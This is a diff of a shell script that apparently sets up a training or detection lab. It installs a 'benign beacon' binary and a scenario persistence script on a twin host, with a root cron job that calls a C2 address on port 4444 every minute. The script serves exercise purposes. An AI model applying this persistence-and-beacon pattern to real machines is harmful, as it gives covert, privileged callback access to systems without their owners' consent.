@@ -111,7 +111,7 @@ EOS
 say "installing benign beacon + persistence + history"
 "${SCP[@]}" "$P1/bin/beacon" "twin@$VIP:/tmp/beacon"
 "${SCP[@]}" "$P1/scenario/persistence/persistence.sh" "twin@$VIP:/tmp/persistence.sh"
-"${SSH[@]}" "twin@$VIP" "sed 's/10\\.64\\.0\\.50/$C2IP/g' /tmp/persistence.sh > /tmp/persistence.sh.new && mv /tmp/persistence.sh.new /tmp/persistence.sh && printf '%s\n' '* * * * * root /opt/beacon/beacon --host $C2IP --port 4444 --attempts 3 --log /var/log/twin-beacon.log >> /var/log/twin-beacon.log 2>&1' | sudo tee /etc/cron.d/twin-beacon >/dev/null && chmod 644 /etc/cron.d/twin-beacon && sudo install -m 0755 /tmp/beacon /opt/beacon/beacon 2>/dev/null || (sudo mkdir -p /opt/beacon && sudo install -m 0755 /tmp/beacon /opt/beacon/beacon); sha256sum /opt/beacon/beacon /etc/cron.d/twin-beacon" 2>&1 | tee -a "$LOG"
+"${SSH[@]}" "twin@$VIP" "sed 's/10\\.64\\.0\\.50/$C2IP/g' /tmp/persistence.sh > /tmp/persistence.sh.new && mv /tmp/persistence.sh.new /tmp/persistence.sh && printf '%s\n' '* * * * * root /opt/beacon/beacon --host $C2IP --port 4444 --attempts 3 --log /var/log/twin-beacon.log >> /var/log/twin-beacon.log 2>&1' | sudo tee /etc/cron.d/twin-beacon >/dev/null && sudo chmod 644 /etc/cron.d/twin-beacon && sudo install -m 0755 /tmp/beacon /opt/beacon/beacon 2>/dev/null || (sudo mkdir -p /opt/beacon && sudo install -m 0755 /tmp/beacon /opt/beacon/beacon); sha256sum /opt/beacon/beacon /etc/cron.d/twin-beacon" 2>&1 | tee -a "$LOG"
 
 "${SSH[@]}" "twin@$VIP" 'bash -s' <<EOS 2>&1 | tee -a "$LOG"
 set -e
